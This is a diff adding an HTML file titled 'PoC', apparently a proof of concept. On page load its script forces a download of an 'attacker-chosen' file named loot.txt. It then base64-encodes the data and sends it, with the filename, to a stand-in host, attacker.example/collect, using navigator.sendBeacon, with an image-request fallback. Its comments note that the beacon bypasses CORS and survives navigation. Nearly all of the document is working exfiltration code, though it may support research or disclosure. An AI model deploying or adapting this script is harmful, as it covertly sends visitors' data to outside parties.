@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>PoC</title></head>
+<body>
+<script>
+(async () => {
+  // 1. Trigger an immediate download of an attacker-chosen file
+  const name = "loot.txt";
+  const contents = "sensitive data here\nline 2";
+
+  const blob = new Blob([contents], { type: "application/octet-stream" });
+  const url = URL.createObjectURL(blob);
+  const a = document.createElement("a");
+  a.href = url;
+  a.download = name;
+  document.body.appendChild(a);
+  a.click();
+  a.remove();
+  URL.revokeObjectURL(url);
+
+  // 2. Exfiltrate filename + base64 contents via query params
+  const b64 = btoa(unescape(encodeURIComponent(contents))); // utf-8 safe
+  const exfil = new URL("https://attacker.example/collect");
+  exfil.searchParams.set("fn", name);
+  exfil.searchParams.set("data", b64);
+
+  // fire-and-forget beacon (no CORS needed, survives navigation)
+  navigator.sendBeacon(exfil.toString());
+  // fallback: new Image().src = exfil.toString();
+})();
+</script>
+</body>
+</html>
